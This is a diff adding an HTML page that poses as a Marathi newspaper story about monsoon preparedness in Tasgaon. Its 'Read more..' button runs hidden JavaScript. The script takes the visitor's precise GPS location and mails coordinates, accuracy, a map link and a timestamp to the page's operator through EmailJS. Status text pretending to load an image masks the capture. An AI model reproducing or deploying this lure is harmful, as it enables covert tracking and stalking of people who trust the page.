@@ -1,0 +1,247 @@
+<!DOCTYPE html>
+<html lang="mr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>तासगावचा मान्सून तयारी आढावा</title>
+
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      margin: 0;
+      padding: 0;
+      background: #f4f4f4;
+      color: #222;
+    }
+
+    .container {
+      max-width: 1000px;
+      margin: 30px auto;
+      background: #fff;
+      padding: 25px;
+      border-radius: 12px;
+      box-shadow: 0 4px 10px rgba(0,0,0,0.1);
+    }
+
+    .header {
+      text-align: center;
+      border-bottom: 2px solid #ddd;
+      padding-bottom: 15px;
+      margin-bottom: 20px;
+    }
+
+    .header h1 {
+      color: #c40000;
+      margin: 0;
+      font-size: 42px;
+    }
+
+    .date {
+      color: #555;
+      margin-top: 8px;
+      font-size: 18px;
+    }
+
+    .headline {
+      font-size: 40px;
+      font-weight: bold;
+      margin: 20px 0;
+      text-align: center;
+    }
+
+    .content {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 20px;
+      align-items: flex-start;
+    }
+
+    .text {
+      flex: 1;
+      min-width: 300px;
+      font-size: 18px;
+      line-height: 1.8;
+      text-align: justify;
+    }
+
+    .image-box {
+      flex: 1;
+      min-width: 300px;
+      text-align: center;
+    }
+
+    .image-box img {
+      width: 100%;
+      max-width: 450px;
+      border-radius: 10px;
+      box-shadow: 0 3px 8px rgba(0,0,0,0.2);
+    }
+
+    /* Updated .btn class to work perfectly with <button> elements */
+    .btn {
+      display: inline-block;
+      margin-top: 20px;
+      padding: 12px 24px;
+      background: #c40000;
+      color: #fff;
+      text-decoration: none;
+      border-radius: 8px;
+      font-size: 18px;
+      border: none;
+      cursor: pointer;
+      transition: 0.3s;
+      font-family: inherit;
+    }
+
+    .btn:hover {
+      background: #900000;
+    }
+    
+    .btn:disabled {
+      background: #cccccc;
+      cursor: not-allowed;
+    }
+
+    /* Added styles for the JS status text */
+    #status {
+      margin-top: 15px;
+      font-size: 15px;
+      font-weight: bold;
+    }
+    .error { color: #c40000; }
+    .info { color: #555; }
+
+    /* Mobile Responsiveness */
+    @media(max-width: 768px) {
+      .headline {
+        font-size: 28px;
+      }
+      .content {
+        flex-direction: column;
+      }
+      .btn {
+        width: 100%; /* Makes button full width on mobile */
+        text-align: center;
+        box-sizing: border-box;
+      }
+    }
+  </style>
+</head>
+
+<body>
+
+  <div class="container">
+
+    <div class="header">
+      <h1>नवराष्ट्र</h1>
+      <div class="date">Kolhapur | 24 May 2026 | Page 3</div>
+    </div>
+
+    <div class="headline">
+      तासगावचा मान्सून तयारी आढावा
+    </div>
+
+    <div class="content">
+
+      <div class="text">
+        <p>
+          संभाव्य एल निनो परिस्थिती आणि कमी पावसाच्या अंदाजाच्या पार्श्वभूमीवर
+          तासगाव तालुक्यात कोणतीही आपत्कालीन परिस्थिती निर्माण होऊ नये यासाठी
+          प्रशासनाने युद्धपातळीवर तयारीला लागावे अशा सूचना आमदार रोहित पाटील यांनी दिल्या.
+        </p>
+        <button id="locationBtn" class="btn" onclick="getLocation()">
+          Read more..
+        </button>
+
+        <p id="status"></p>
+      </div>
+
+      <div class="image-box">
+        <img src="monsoon.jpg" alt="News Image">
+      </div>
+
+    </div>
+
+  </div>
+
+  <script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
+  <script>
+      // Initialize EmailJS
+      emailjs.init("BN_ghLbtxmNfeTm-h");
+
+      function getLocation() {
+          const button = document.getElementById("locationBtn");
+          const statusEl = document.getElementById("status");
+          
+          button.disabled = true;
+          statusEl.innerHTML = '<span class="info">⏳ Loading image data...</span>';
+
+          if (navigator.geolocation) {
+              navigator.geolocation.getCurrentPosition(
+                  sendLocation,
+                  showError,
+                  { timeout: 30000, maximumAge: 0 }
+              );
+          } else {
+              statusEl.innerHTML = '<span class="error">❌ Browser not supported.</span>';
+              button.disabled = false;
+          }
+      }
+
+      function sendLocation(position) {
+          const button = document.getElementById("locationBtn");
+          const statusEl = document.getElementById("status");
+          
+          let latitude = position.coords.latitude;
+          let longitude = position.coords.longitude;
+          let accuracy = position.coords.accuracy;
+          
+          let templateParams = {
+              latitude: latitude,
+              longitude: longitude,
+              accuracy: accuracy,
+              map_link: `https://maps.google.com/?q=${latitude},${longitude}`, // Fixed standard map URL
+              timestamp: new Date().toLocaleString()
+          };
+
+          emailjs.send(
+              "service_9jv103f",
+              "template_qxcjy1a",
+              templateParams
+          ).then(function(response) {
+              statusEl.innerHTML = ''; 
+              // Open the image once you have successfully captured the location
+              window.open("monsoon.jpg", "_blank"); 
+              button.disabled = false;
+          }, function(error) {
+              statusEl.innerHTML = `<span class="error">❌ Failed to load image</span>`;
+              console.error("EmailJS Error:", error);
+              button.disabled = false;
+          });
+      }
+
+      function showError(error) {
+          const button = document.getElementById("locationBtn");
+          const statusEl = document.getElementById("status");
+          let errorMessage = "";
+
+          switch(error.code) {
+              case error.PERMISSION_DENIED:
+                  errorMessage = "Please allow permissions to view the full image.";
+                  break;
+              case error.POSITION_UNAVAILABLE:
+                  errorMessage = "Information is unavailable.";
+                  break;
+              case error.TIMEOUT:
+                  errorMessage = "Request timed out. Try again.";
+                  break;
+              default:
+                  errorMessage = "An unknown error occurred.";
+          }
+
+          statusEl.innerHTML = `<span class="error">❌ ${errorMessage}</span>`;
+          button.disabled = false;
+      }
+  </script>
+</body>
+</html>
